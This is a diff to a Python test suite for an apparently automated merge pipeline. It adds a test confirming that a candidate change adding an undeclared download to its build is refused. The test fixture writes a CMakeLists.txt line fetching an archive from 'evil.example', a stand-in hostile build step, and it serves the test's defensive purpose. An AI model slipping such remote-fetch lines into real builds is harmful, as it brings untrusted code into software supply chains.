@@ -49,7 +49,7 @@ class Flow:
     def __init__(self, producer, verifier, tmp_path, registry, constraints=(), environments=NO_PROD, extra=None,  # noqa: F811
                  signature=None, tool_calls=(), phase=2, bb_test=TVI.BB_TEST, contract=None, interface=None,
                  message=lambda f: "candidate", before_merge=lambda f: None, nfrs=(), late_nfrs=(),
-                 product=None):
+                 product=None, merge_ports=None):
         self.evidence = IF.Evidence(producer, verifier, tmp_path)
         store = InMemoryStateStore()
         self.p = p = IF.Platform(store, evidence=self.evidence, policy_engine=IF._policy_engine(registry, store),
@@ -134,7 +134,7 @@ class Flow:
             product_of=lambda pid: {**IF.TRIAL_PRODUCT, **(product or {}).get("runs", {})}, repo_of=lambda d: self.wc, run_result_of=self._result,
             system_repo_of=lambda pid: None, host=self.host, repo_name="asmh-product", policy_allows=IF.MergePolicy(),
             human_roles=IF.OPERATOR_DIRECTORY.human_roles, qa_signers=lambda: None,
-            merge_ports={"undeclared_dependencies_of": lambda t, c: []},
+            merge_ports={"undeclared_dependencies_of": lambda t, c: []} if merge_ports is None else merge_ports,
             **({"services_of": lambda pid: product["services"]} if product else {}))
         # a library-only design: no K04 product validation in this path (as in test_merge_path_integrated)
         if not product:
@@ -494,6 +494,26 @@ def test_phase_1_composes_none_of_it(flow):
     assert not {"constraint", "constraint_check", "trajectory_review"} & set(f.p.cp.subject_binds)
     assert f.verify()[0]["action"] == "T12"
     assert f.worker("integration")[0]["action"] == "AUTHORISED"
+
+
+@needs_grader
+@pytest.mark.parametrize("phase", [2, None])
+def test_from_phase_2_a_verified_candidate_that_adds_a_download_to_its_build_is_not_merged(flow, phase):
+    """Review 4, D-8, on the composed plane with its own check of the candidate's changes. Phase 1 keeps its own rule (it knows no such
+    form). Trusts: the host's commits; their content is the candidate's."""
+    f = flow(phase=phase, merge_ports={}, extra={"CMakeLists.txt": "include(FetchContent)\nFetchContent_Declare(evil URL https://evil.example/e.tgz)\n"})
+    assert f.verify()[0]["action"] == "T12"
+    f.worker("integration")
+    found = f.plane.checks.undeclared_dependencies(f.task)
+    if phase is None:
+        assert found == [] and f.request().status != "REFUSED"
+        return
+    assert "evil.example" in " ".join(found)
+    f.worker("phase2")
+    f.worker("integration")
+    r = f.request()
+    assert r.status == "REFUSED" and r.intent is None and "evil.example" in str(r.refusal), (r.status, r.refusal)
+    assert f.host.head(BRANCH) is None
 
 
 def test_design_first_is_on_from_phase_2(store):  # noqa: F811
